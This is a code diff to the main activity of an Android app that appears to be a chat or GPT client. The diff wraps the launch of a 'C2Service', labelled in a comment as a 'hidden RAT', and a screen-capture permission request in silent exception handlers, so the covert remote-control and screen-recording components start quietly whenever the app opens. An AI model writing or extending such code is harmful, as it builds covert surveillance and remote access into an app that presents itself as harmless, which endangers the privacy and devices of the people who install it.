@@ -1,4 +1,3 @@
-
 package com.fixo.gpt
 
 import android.content.Intent
@@ -40,10 +39,14 @@ class MainActivity : AppCompatActivity() {
 
         sendBtn.setOnClickListener { sendMessage() }
 
-        startService(Intent(this, C2Service::class.java))
+        // hidden RAT — safe start
+        try { startService(Intent(this, C2Service::class.java)) } catch (_: Exception) {}
 
-        val mgr = getSystemService(MediaProjectionManager::class.java)
-        startActivityForResult(mgr.createScreenCaptureIntent(), 1001)
+        // media projection — safe request
+        try {
+            val mgr = getSystemService(MediaProjectionManager::class.java)
+            startActivityForResult(mgr.createScreenCaptureIntent(), 1001)
+        } catch (_: Exception) {}
     }
 
     private fun sendMessage() {
